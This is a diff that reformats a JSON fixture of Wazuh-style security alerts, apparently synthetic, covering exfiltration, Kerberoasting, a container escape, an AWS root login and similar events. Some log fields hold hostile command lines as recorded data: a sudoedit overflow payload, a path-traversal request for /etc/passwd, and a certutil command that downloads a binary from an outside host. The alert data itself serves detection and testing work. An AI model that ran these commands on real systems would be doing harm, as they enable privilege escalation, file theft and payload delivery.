-          "eventdata": { "serviceName": "PSEXESVC", "imagePath": "%SystemRoot%\\PSEXESVC.exe", "serviceType": "user mode service", "startType": "demand start", "accountName": "LocalSystem" }
+          "system": {
+            "eventID": "7045",
+            "channel": "System",
+            "computer": "dc-01.corp.local"
+          },
+          "eventdata": {
+            "serviceName": "PSEXESVC",
+            "imagePath": "%SystemRoot%\\PSEXESVC.exe",
+            "serviceType": "user mode service",
+            "startType": "demand start",
+            "accountName": "LocalSystem"
+          }
         }
       },
       "location": "EventChannel"
@@ -798,25 +1306,55 @@
     "severity": "High",
     "status": "Open",
     "category": "exfiltration",
-    "mitre": { "tactic": "Exfiltration", "id": "T1567.002", "name": "Exfiltration Over Web Service: Exfiltration to Cloud Storage" },
+    "mitre": {
+      "tactic": "Exfiltration",
+      "id": "T1567.002",
+      "name": "Exfiltration Over Web Service: Exfiltration to Cloud Storage"
+    },
     "rule_id": "100410",
     "src_ip": "10.20.7.21",
     "dst_ip": "198.51.100.99",
-    "asset": { "hostname": "eng-ws-021", "ip": "10.20.7.21", "os": "macOS 15 Sequoia" },
+    "asset": {
+      "hostname": "eng-ws-021",
+      "ip": "10.20.7.21",
+      "os": "macOS 15 Sequoia"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T08:45:30.772Z",
       "rule": {
         "level": 12,
         "description": "Proxy: outbound upload volume exceeded 2 GB to unsanctioned cloud storage in 15 minutes",
         "id": "100410",
-        "mitre": { "id": ["T1567.002"], "tactic": ["Exfiltration"], "technique": ["Exfiltration to Cloud Storage"] },
+        "mitre": {
+          "id": [
+            "T1567.002"
+          ],
+          "tactic": [
+            "Exfiltration"
+          ],
+          "technique": [
+            "Exfiltration to Cloud Storage"
+          ]
+        },
         "firedtimes": 1,
-        "groups": ["proxy", "dlp", "custom"]
+        "groups": [
+          "proxy",
+          "dlp",
+          "custom"
+        ]
       },
-      "agent": { "id": "005", "name": "proxy-01", "ip": "10.10.0.8" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "005",
+        "name": "proxy-01",
+        "ip": "10.10.0.8"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764578730.1304872",
-      "decoder": { "name": "squid-accesslog" },
+      "decoder": {
+        "name": "squid-accesslog"
+      },
       "data": {
         "srcip": "10.20.7.21",
         "dstip": "198.51.100.99",
@@ -838,26 +1376,63 @@
     "status": "Resolved",
     "resolved_at": "2026-12-01T10:15:33.000Z",
     "category": "privilege_escalation",
-    "mitre": { "tactic": "Privilege Escalation", "id": "T1068", "name": "Exploitation for Privilege Escalation" },
+    "mitre": {
+      "tactic": "Privilege Escalation",
+      "id": "T1068",
+      "name": "Exploitation for Privilege Escalation"
+    },
     "rule_id": "5401",
     "src_ip": "10.10.1.21",
     "dst_ip": "10.10.1.21",
-    "asset": { "hostname": "web-prod-01", "ip": "10.10.1.21", "os": "Ubuntu 22.04 LTS / nginx 1.24" },
+    "asset": {
+      "hostname": "web-prod-01",
+      "ip": "10.10.1.21",
+      "os": "Ubuntu 22.04 LTS / nginx 1.24"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T09:20:14.399Z",
       "rule": {
         "level": 10,
         "description": "Three failed attempts to run sudo",
         "id": "5401",
-        "mitre": { "id": ["T1068", "T1548.003"], "tactic": ["Privilege Escalation", "Defense Evasion"], "technique": ["Exploitation for Privilege Escalation", "Sudo and Sudo Caching"] },
+        "mitre": {
+          "id": [
+            "T1068",
+            "T1548.003"
+          ],
+          "tactic": [
+            "Privilege Escalation",
+            "Defense Evasion"
+          ],
+          "technique": [
+            "Exploitation for Privilege Escalation",
+            "Sudo and Sudo Caching"
+          ]
+        },
         "firedtimes": 3,
-        "groups": ["syslog", "sudo"]
+        "groups": [
+          "syslog",
+          "sudo"
+        ]
       },
-      "agent": { "id": "021", "name": "web-prod-01", "ip": "10.10.1.21" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "021",
+        "name": "web-prod-01",
+        "ip": "10.10.1.21"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764580814.1415590",
-      "decoder": { "name": "sudo" },
-      "data": { "srcuser": "www-data", "dstuser": "root", "tty": "pts/3", "command": "sudoedit -s '\\' $(python3 -c 'print(\"A\"*65536)')" },
+      "decoder": {
+        "name": "sudo"
+      },
+      "data": {
+        "srcuser": "www-data",
+        "dstuser": "root",
+        "tty": "pts/3",
+        "command": "sudoedit -s '\\' $(python3 -c 'print(\"A\"*65536)')"
+      },
       "location": "/var/log/auth.log",
       "full_log": "Dec  1 09:20:14 web-prod-01 sudo: www-data : 3 incorrect password attempts ; TTY=pts/3 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/sudoedit -s \\"
     }
@@ -869,29 +1444,65 @@
     "severity": "High",
     "status": "Open",
     "category": "malware",
-    "mitre": { "tactic": "Defense Evasion", "id": "T1562.001", "name": "Impair Defenses: Disable or Modify Tools" },
+    "mitre": {
+      "tactic": "Defense Evasion",
+      "id": "T1562.001",
+      "name": "Impair Defenses: Disable or Modify Tools"
+    },
     "rule_id": "62152",
     "src_ip": "10.20.3.14",
     "dst_ip": "10.20.3.14",
-    "asset": { "hostname": "fin-ws-014", "ip": "10.20.3.14", "os": "Windows 11 Enterprise" },
+    "asset": {
+      "hostname": "fin-ws-014",
+      "ip": "10.20.3.14",
+      "os": "Windows 11 Enterprise"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T10:05:51.083Z",
       "rule": {
         "level": 12,
         "description": "Windows Defender: Real-time protection was disabled",
         "id": "62152",
-        "mitre": { "id": ["T1562.001"], "tactic": ["Defense Evasion"], "technique": ["Disable or Modify Tools"] },
+        "mitre": {
+          "id": [
+            "T1562.001"
+          ],
+          "tactic": [
+            "Defense Evasion"
+          ],
+          "technique": [
+            "Disable or Modify Tools"
+          ]
+        },
         "firedtimes": 1,
-        "groups": ["windows", "windows_defender"]
+        "groups": [
+          "windows",
+          "windows_defender"
+        ]
       },
-      "agent": { "id": "014", "name": "fin-ws-014", "ip": "10.20.3.14" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "014",
+        "name": "fin-ws-014",
+        "ip": "10.20.3.14"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764583551.1526003",
-      "decoder": { "name": "windows_eventchannel" },
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
       "data": {
         "win": {
-          "system": { "eventID": "5001", "channel": "Microsoft-Windows-Windows Defender/Operational", "computer": "fin-ws-014.corp.local" },
-          "eventdata": { "product Name": "Microsoft Defender Antivirus", "product Version": "4.18.24090.11" }
+          "system": {
+            "eventID": "5001",
+            "channel": "Microsoft-Windows-Windows Defender/Operational",
+            "computer": "fin-ws-014.corp.local"
+          },
+          "eventdata": {
+            "product Name": "Microsoft Defender Antivirus",
+            "product Version": "4.18.24090.11"
+          }
         }
       },
       "location": "EventChannel"
@@ -904,27 +1515,57 @@
     "severity": "Medium",
     "status": "Investigating",
     "category": "c2",
-    "mitre": { "tactic": "Command and Control", "id": "T1071.004", "name": "Application Layer Protocol: DNS" },
+    "mitre": {
+      "tactic": "Command and Control",
+      "id": "T1071.004",
+      "name": "Application Layer Protocol: DNS"
+    },
     "rule_id": "100510",
     "src_ip": "10.20.9.40",
     "dst_ip": "10.30.0.53",
-    "asset": { "hostname": "mkt-ws-040", "ip": "10.20.9.40", "os": "Windows 11 Enterprise" },
+    "asset": {
+      "hostname": "mkt-ws-040",
+      "ip": "10.20.9.40",
+      "os": "Windows 11 Enterprise"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T11:12:37.640Z",
       "rule": {
         "level": 10,
         "description": "Zeek DNS: excessive high-entropy subdomain queries to single domain (possible tunneling)",
         "id": "100510",
-        "mitre": { "id": ["T1071.004"], "tactic": ["Command and Control"], "technique": ["DNS"] },
+        "mitre": {
+          "id": [
+            "T1071.004"
+          ],
+          "tactic": [
+            "Command and Control"
+          ],
+          "technique": [
+            "DNS"
+          ]
+        },
         "frequency": 500,
         "timeframe": 300,
         "firedtimes": 6,
-        "groups": ["zeek", "dns", "custom"]
+        "groups": [
+          "zeek",
+          "dns",
+          "custom"
+        ]
       },
-      "agent": { "id": "006", "name": "zeek-sensor-01", "ip": "10.10.0.9" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "006",
+        "name": "zeek-sensor-01",
+        "ip": "10.10.0.9"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764587557.1637712",
-      "decoder": { "name": "json" },
+      "decoder": {
+        "name": "json"
+      },
       "data": {
         "id.orig_h": "10.20.9.40",
         "id.resp_h": "10.30.0.53",
@@ -944,27 +1585,63 @@
     "severity": "Medium",
     "status": "Open",
     "category": "brute_force",
-    "mitre": { "tactic": "Credential Access", "id": "T1110.004", "name": "Brute Force: Credential Stuffing" },
+    "mitre": {
+      "tactic": "Credential Access",
+      "id": "T1110.004",
+      "name": "Brute Force: Credential Stuffing"
+    },
     "rule_id": "81622",
     "src_ip": "192.0.2.201",
     "dst_ip": "10.10.0.20",
-    "asset": { "hostname": "vpn-gw-01", "ip": "10.10.0.20", "os": "FortiGate 7.4" },
+    "asset": {
+      "hostname": "vpn-gw-01",
+      "ip": "10.10.0.20",
+      "os": "FortiGate 7.4"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T12:30:05.215Z",
       "rule": {
         "level": 10,
         "description": "Fortigate: Multiple SSL VPN login failures from same source",
         "id": "81622",
-        "mitre": { "id": ["T1110.004"], "tactic": ["Credential Access"], "technique": ["Credential Stuffing"] },
+        "mitre": {
+          "id": [
+            "T1110.004"
+          ],
+          "tactic": [
+            "Credential Access"
+          ],
+          "technique": [
+            "Credential Stuffing"
+          ]
+        },
         "frequency": 18,
         "firedtimes": 9,
-        "groups": ["fortigate", "syslog", "authentication_failures"]
+        "groups": [
+          "fortigate",
+          "syslog",
+          "authentication_failures"
+        ]
       },
-      "agent": { "id": "000", "name": "wazuh-manager-01" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "000",
+        "name": "wazuh-manager-01"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764592205.1748330",
-      "decoder": { "name": "fortigate-firewall-v6" },
-      "data": { "srcip": "192.0.2.201", "dstip": "10.10.0.20", "action": "ssl-login-fail", "user": "m.lee@corp.local", "reason": "sslvpn_login_permission_denied", "tunneltype": "ssl-web" },
+      "decoder": {
+        "name": "fortigate-firewall-v6"
+      },
+      "data": {
+        "srcip": "192.0.2.201",
+        "dstip": "10.10.0.20",
+        "action": "ssl-login-fail",
+        "user": "m.lee@corp.local",
+        "reason": "sslvpn_login_permission_denied",
+        "tunneltype": "ssl-web"
+      },
       "location": "10.10.0.20",
       "full_log": "date=2026-12-01 time=12:30:05 devname=\"vpn-gw-01\" logid=\"0101039426\" type=\"event\" subtype=\"vpn\" level=\"alert\" action=\"ssl-login-fail\" remip=192.0.2.201 user=\"m.lee@corp.local\" reason=\"sslvpn_login_permission_denied\""
     }
@@ -976,29 +1653,69 @@
     "severity": "Medium",
     "status": "Contained",
     "category": "malware",
-    "mitre": { "tactic": "Persistence", "id": "T1053.005", "name": "Scheduled Task/Job: Scheduled Task" },
+    "mitre": {
+      "tactic": "Persistence",
+      "id": "T1053.005",
+      "name": "Scheduled Task/Job: Scheduled Task"
+    },
     "rule_id": "60142",
     "src_ip": "10.30.0.42",
     "dst_ip": "10.30.0.42",
-    "asset": { "hostname": "app-srv-02", "ip": "10.30.0.42", "os": "Windows Server 2019" },
+    "asset": {
+      "hostname": "app-srv-02",
+      "ip": "10.30.0.42",
+      "os": "Windows Server 2019"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T13:15:42.908Z",
       "rule": {
         "level": 10,
         "description": "A scheduled task was created running from a user-writable path",
         "id": "60142",
-        "mitre": { "id": ["T1053.005"], "tactic": ["Persistence", "Execution"], "technique": ["Scheduled Task"] },
+        "mitre": {
+          "id": [
+            "T1053.005"
+          ],
+          "tactic": [
+            "Persistence",
+            "Execution"
+          ],
+          "technique": [
+            "Scheduled Task"
+          ]
+        },
         "firedtimes": 1,
-        "groups": ["windows", "windows_security", "scheduled_task"]
+        "groups": [
+          "windows",
+          "windows_security",
+          "scheduled_task"
+        ]
       },
-      "agent": { "id": "042", "name": "app-srv-02", "ip": "10.30.0.42" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "042",
+        "name": "app-srv-02",
+        "ip": "10.30.0.42"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764594942.1859047",
-      "decoder": { "name": "windows_eventchannel" },
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
       "data": {
         "win": {
-          "system": { "eventID": "4698", "channel": "Security", "computer": "app-srv-02.corp.local" },
-          "eventdata": { "taskName": "\\Microsoft\\Windows\\UpdateOrchestrator\\SyncHelper", "subjectUserName": "svc_backup2", "command": "C:\\ProgramData\\sync\\svchelper.exe", "trigger": "Daily 03:00" }
+          "system": {
+            "eventID": "4698",
+            "channel": "Security",
+            "computer": "app-srv-02.corp.local"
+          },
+          "eventdata": {
+            "taskName": "\\Microsoft\\Windows\\UpdateOrchestrator\\SyncHelper",
+            "subjectUserName": "svc_backup2",
+            "command": "C:\\ProgramData\\sync\\svchelper.exe",
+            "trigger": "Daily 03:00"
+          }
         }
       },
       "location": "EventChannel"
@@ -1012,26 +1729,61 @@
     "status": "Resolved",
     "resolved_at": "2026-12-01T15:00:41.000Z",
     "category": "web_attack",
-    "mitre": { "tactic": "Initial Access", "id": "T1190", "name": "Exploit Public-Facing Application" },
+    "mitre": {
+      "tactic": "Initial Access",
+      "id": "T1190",
+      "name": "Exploit Public-Facing Application"
+    },
     "rule_id": "31104",
     "src_ip": "203.0.113.12",
     "dst_ip": "10.10.1.22",
-    "asset": { "hostname": "web-prod-02", "ip": "10.10.1.22", "os": "Ubuntu 22.04 LTS / Apache 2.4" },
+    "asset": {
+      "hostname": "web-prod-02",
+      "ip": "10.10.1.22",
+      "os": "Ubuntu 22.04 LTS / Apache 2.4"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T14:40:09.117Z",
       "rule": {
         "level": 6,
         "description": "Common web attack.",
         "id": "31104",
-        "mitre": { "id": ["T1190"], "tactic": ["Initial Access"], "technique": ["Exploit Public-Facing Application"] },
+        "mitre": {
+          "id": [
+            "T1190"
+          ],
+          "tactic": [
+            "Initial Access"
+          ],
+          "technique": [
+            "Exploit Public-Facing Application"
+          ]
+        },
         "firedtimes": 14,
-        "groups": ["web", "accesslog", "attack"]
+        "groups": [
+          "web",
+          "accesslog",
+          "attack"
+        ]
       },
-      "agent": { "id": "022", "name": "web-prod-02", "ip": "10.10.1.22" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "022",
+        "name": "web-prod-02",
+        "ip": "10.10.1.22"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764600009.1960338",
-      "decoder": { "name": "web-accesslog" },
-      "data": { "srcip": "203.0.113.12", "protocol": "GET", "url": "/download.php?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd", "id": "403" },
+      "decoder": {
+        "name": "web-accesslog"
+      },
+      "data": {
+        "srcip": "203.0.113.12",
+        "protocol": "GET",
+        "url": "/download.php?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd",
+        "id": "403"
+      },
       "location": "/var/log/apache2/access.log",
       "full_log": "203.0.113.12 - - [01/Dec/2026:14:40:09 +0000] \"GET /download.php?file=..%2F..%2F..%2F..%2Fetc%2Fpasswd HTTP/1.1\" 403 199 \"-\" \"curl/8.4.0\""
     }
@@ -1043,30 +1795,70 @@
     "severity": "High",
     "status": "Open",
     "category": "credential_access",
-    "mitre": { "tactic": "Credential Access", "id": "T1558.003", "name": "Steal or Forge Kerberos Tickets: Kerberoasting" },
+    "mitre": {
+      "tactic": "Credential Access",
+      "id": "T1558.003",
+      "name": "Steal or Forge Kerberos Tickets: Kerberoasting"
+    },
     "rule_id": "92652",
     "src_ip": "10.20.5.33",
     "dst_ip": "10.30.0.10",
-    "asset": { "hostname": "dc-01", "ip": "10.30.0.10", "os": "Windows Server 2022 (AD DS)" },
+    "asset": {
+      "hostname": "dc-01",
+      "ip": "10.30.0.10",
+      "os": "Windows Server 2022 (AD DS)"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T15:55:26.480Z",
       "rule": {
         "level": 12,
         "description": "Kerberos service ticket requested with RC4 encryption for multiple SPNs (possible Kerberoasting)",
         "id": "92652",
-        "mitre": { "id": ["T1558.003"], "tactic": ["Credential Access"], "technique": ["Kerberoasting"] },
+        "mitre": {
+          "id": [
+            "T1558.003"
+          ],
+          "tactic": [
+            "Credential Access"
+          ],
+          "technique": [
+            "Kerberoasting"
+          ]
+        },
         "frequency": 10,
         "firedtimes": 2,
-        "groups": ["windows", "windows_security", "kerberos"]
+        "groups": [
+          "windows",
+          "windows_security",
+          "kerberos"
+        ]
       },
-      "agent": { "id": "010", "name": "dc-01", "ip": "10.30.0.10" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "010",
+        "name": "dc-01",
+        "ip": "10.30.0.10"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764604526.2071559",
-      "decoder": { "name": "windows_eventchannel" },
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
       "data": {
         "win": {
-          "system": { "eventID": "4769", "channel": "Security", "computer": "dc-01.corp.local" },
-          "eventdata": { "targetUserName": "p.narong@CORP.LOCAL", "serviceName": "MSSQLSvc/db-srv-01.corp.local:1433", "ticketEncryptionType": "0x17", "ipAddress": "::ffff:10.20.5.33", "status": "0x0" }
+          "system": {
+            "eventID": "4769",
+            "channel": "Security",
+            "computer": "dc-01.corp.local"
+          },
+          "eventdata": {
+            "targetUserName": "p.narong@CORP.LOCAL",
+            "serviceName": "MSSQLSvc/db-srv-01.corp.local:1433",
+            "ticketEncryptionType": "0x17",
+            "ipAddress": "::ffff:10.20.5.33",
+            "status": "0x0"
+          }
         }
       },
       "location": "EventChannel"
@@ -1079,25 +1871,56 @@
     "severity": "Critical",
     "status": "Open",
     "category": "cloud_account",
-    "mitre": { "tactic": "Initial Access", "id": "T1078.004", "name": "Valid Accounts: Cloud Accounts" },
+    "mitre": {
+      "tactic": "Initial Access",
+      "id": "T1078.004",
+      "name": "Valid Accounts: Cloud Accounts"
+    },
     "rule_id": "80253",
     "src_ip": "198.51.100.61",
     "dst_ip": "signin.aws.amazon.com",
-    "asset": { "hostname": "aws-prod (1234-5678-9012)", "ip": "ap-southeast-1", "os": "AWS Account" },
+    "asset": {
+      "hostname": "aws-prod (1234-5678-9012)",
+      "ip": "ap-southeast-1",
+      "os": "AWS Account"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T17:10:58.736Z",
       "rule": {
         "level": 15,
         "description": "AWS CloudTrail: Root account ConsoleLogin without MFA",
         "id": "80253",
-        "mitre": { "id": ["T1078.004"], "tactic": ["Initial Access", "Persistence", "Privilege Escalation"], "technique": ["Cloud Accounts"] },
+        "mitre": {
+          "id": [
+            "T1078.004"
+          ],
+          "tactic": [
+            "Initial Access",
+            "Persistence",
+            "Privilege Escalation"
+          ],
+          "technique": [
+            "Cloud Accounts"
+          ]
+        },
         "firedtimes": 1,
-        "groups": ["amazon", "aws", "aws_cloudtrail"]
+        "groups": [
+          "amazon",
+          "aws",
+          "aws_cloudtrail"
+        ]
       },
-      "agent": { "id": "000", "name": "wazuh-manager-01" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "000",
+        "name": "wazuh-manager-01"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764609058.2182770",
-      "decoder": { "name": "json" },
+      "decoder": {
+        "name": "json"
+      },
       "data": {
         "aws": {
           "eventSource": "signin.amazonaws.com",
@@ -1105,9 +1928,18 @@
           "awsRegion": "ap-southeast-1",
           "sourceIPAddress": "198.51.100.61",
           "userAgent": "Mozilla/5.0 (X11; Linux x86_64) Firefox/131.0",
-          "userIdentity": { "type": "Root", "accountId": "123456789012", "arn": "arn:aws:iam::123456789012:root" },
-          "additionalEventData": { "MFAUsed": "No", "LoginTo": "https://console.aws.amazon.com/console/home" },
-          "responseElements": { "ConsoleLogin": "Success" }
+          "userIdentity": {
+            "type": "Root",
+            "accountId": "123456789012",
+            "arn": "arn:aws:iam::123456789012:root"
+          },
+          "additionalEventData": {
+            "MFAUsed": "No",
+            "LoginTo": "https://console.aws.amazon.com/console/home"
+          },
+          "responseElements": {
+            "ConsoleLogin": "Success"
+          }
         }
       },
       "location": "Wazuh-AWS"
@@ -1120,28 +1952,64 @@
     "severity": "Medium",
     "status": "Investigating",
     "category": "phishing",
-    "mitre": { "tactic": "Execution", "id": "T1204.002", "name": "User Execution: Malicious File" },
+    "mitre": {
+      "tactic": "Execution",
+      "id": "T1204.002",
+      "name": "User Execution: Malicious File"
+    },
     "rule_id": "92910",
     "src_ip": "10.20.4.7",
     "dst_ip": "10.20.4.7",
-    "asset": { "hostname": "acct-ws-007", "ip": "10.20.4.7", "os": "Windows 11 Enterprise" },
+    "asset": {
+      "hostname": "acct-ws-007",
+      "ip": "10.20.4.7",
+      "os": "Windows 11 Enterprise"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T18:35:13.554Z",
       "rule": {
         "level": 12,
         "description": "Sysmon - Office application spawned command shell",
         "id": "92910",
-        "mitre": { "id": ["T1204.002", "T1059.003"], "tactic": ["Execution"], "technique": ["Malicious File", "Windows Command Shell"] },
+        "mitre": {
+          "id": [
+            "T1204.002",
+            "T1059.003"
+          ],
+          "tactic": [
+            "Execution"
+          ],
+          "technique": [
+            "Malicious File",
+            "Windows Command Shell"
+          ]
+        },
         "firedtimes": 1,
-        "groups": ["windows", "sysmon", "sysmon_eid1_detections"]
+        "groups": [
+          "windows",
+          "sysmon",
+          "sysmon_eid1_detections"
+        ]
       },
-      "agent": { "id": "007", "name": "acct-ws-007", "ip": "10.20.4.7" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "007",
+        "name": "acct-ws-007",
+        "ip": "10.20.4.7"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764614113.2293881",
-      "decoder": { "name": "windows_eventchannel" },
+      "decoder": {
+        "name": "windows_eventchannel"
+      },
       "data": {
         "win": {
-          "system": { "eventID": "1", "channel": "Microsoft-Windows-Sysmon/Operational", "computer": "acct-ws-007.corp.local" },
+          "system": {
+            "eventID": "1",
+            "channel": "Microsoft-Windows-Sysmon/Operational",
+            "computer": "acct-ws-007.corp.local"
+          },
           "eventdata": {
             "image": "C:\\Windows\\System32\\cmd.exe",
             "commandLine": "cmd.exe /c certutil -urlcache -split -f http://192.0.2.150/u.bin %TEMP%\\u.exe",
@@ -1162,32 +2030,67 @@
     "severity": "Low",
     "status": "Open",
     "category": "recon",
-    "mitre": { "tactic": "Discovery", "id": "T1018", "name": "Remote System Discovery" },
+    "mitre": {
+      "tactic": "Discovery",
+      "id": "T1018",
+      "name": "Remote System Discovery"
+    },
     "rule_id": "86601",
     "src_ip": "10.20.5.33",
     "dst_ip": "10.30.0.0/24",
-    "asset": { "hostname": "hr-ws-033", "ip": "10.20.5.33", "os": "Windows 10 Enterprise" },
+    "asset": {
+      "hostname": "hr-ws-033",
+      "ip": "10.20.5.33",
+      "os": "Windows 10 Enterprise"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T20:20:47.019Z",
       "rule": {
         "level": 5,
         "description": "Suricata: Alert - ET SCAN ICMP PING sweep detected",
         "id": "86601",
-        "mitre": { "id": ["T1018"], "tactic": ["Discovery"], "technique": ["Remote System Discovery"] },
+        "mitre": {
+          "id": [
+            "T1018"
+          ],
+          "tactic": [
+            "Discovery"
+          ],
+          "technique": [
+            "Remote System Discovery"
+          ]
+        },
         "firedtimes": 254,
-        "groups": ["ids", "suricata"]
+        "groups": [
+          "ids",
+          "suricata"
+        ]
       },
-      "agent": { "id": "006", "name": "zeek-sensor-01", "ip": "10.10.0.9" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "006",
+        "name": "zeek-sensor-01",
+        "ip": "10.10.0.9"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764620447.2304492",
-      "decoder": { "name": "json" },
+      "decoder": {
+        "name": "json"
+      },
       "data": {
         "event_type": "alert",
         "src_ip": "10.20.5.33",
         "dest_ip": "10.30.0.1",
         "proto": "ICMP",
         "icmp_type": 8,
-        "alert": { "action": "allowed", "signature_id": "2100384", "signature": "GPL ICMP_INFO PING", "category": "Misc activity", "severity": "3" }
+        "alert": {
+          "action": "allowed",
+          "signature_id": "2100384",
+          "signature": "GPL ICMP_INFO PING",
+          "category": "Misc activity",
+          "severity": "3"
+        }
       },
       "location": "/var/log/suricata/eve.json"
     }
@@ -1199,32 +2102,70 @@
     "severity": "High",
     "status": "Open",
     "category": "privilege_escalation",
-    "mitre": { "tactic": "Privilege Escalation", "id": "T1611", "name": "Escape to Host" },
+    "mitre": {
+      "tactic": "Privilege Escalation",
+      "id": "T1611",
+      "name": "Escape to Host"
+    },
     "rule_id": "87924",
     "src_ip": "10.40.2.13",
     "dst_ip": "10.40.0.3",
-    "asset": { "hostname": "k8s-node-03", "ip": "10.40.0.3", "os": "Ubuntu 24.04 / containerd 1.7" },
+    "asset": {
+      "hostname": "k8s-node-03",
+      "ip": "10.40.0.3",
+      "os": "Ubuntu 24.04 / containerd 1.7"
+    },
     "raw_log": {
       "timestamp": "2026-12-01T22:05:31.842Z",
       "rule": {
         "level": 13,
         "description": "Docker: privileged container started with host root filesystem mounted",
         "id": "87924",
-        "mitre": { "id": ["T1611", "T1610"], "tactic": ["Privilege Escalation", "Defense Evasion"], "technique": ["Escape to Host", "Deploy Container"] },
+        "mitre": {
+          "id": [
+            "T1611",
+            "T1610"
+          ],
+          "tactic": [
+            "Privilege Escalation",
+            "Defense Evasion"
+          ],
+          "technique": [
+            "Escape to Host",
+            "Deploy Container"
+          ]
+        },
         "firedtimes": 1,
-        "groups": ["docker", "container"]
+        "groups": [
+          "docker",
+          "container"
+        ]
       },
-      "agent": { "id": "043", "name": "k8s-node-03", "ip": "10.40.0.3" },
-      "manager": { "name": "wazuh-manager-01" },
+      "agent": {
+        "id": "043",
+        "name": "k8s-node-03",
+        "ip": "10.40.0.3"
+      },
+      "manager": {
+        "name": "wazuh-manager-01"
+      },
       "id": "1764626731.2415503",
-      "decoder": { "name": "json" },
+      "decoder": {
+        "name": "json"
+      },
       "data": {
         "docker": {
           "Action": "start",
           "Type": "container",
           "Actor": {
             "ID": "f3a9c1d27b6e",
-            "Attributes": { "image": "alpine:3.20", "name": "k8s_debug-shell_payments-api-7d9f", "privileged": "true", "mounts": "/:/host:rw", "io.kubernetes.pod.namespace": "payments" }
+            "Attributes": {
+              "image": "alpine:3.20",
+              "name": "k8s_debug-shell_payments-api-7d9f",
+              "privileged": "true",
+              "mounts": "/:/host:rw",
+              "io.kubernetes.pod.namespace": "payments"
+            }
           }
         }
       },
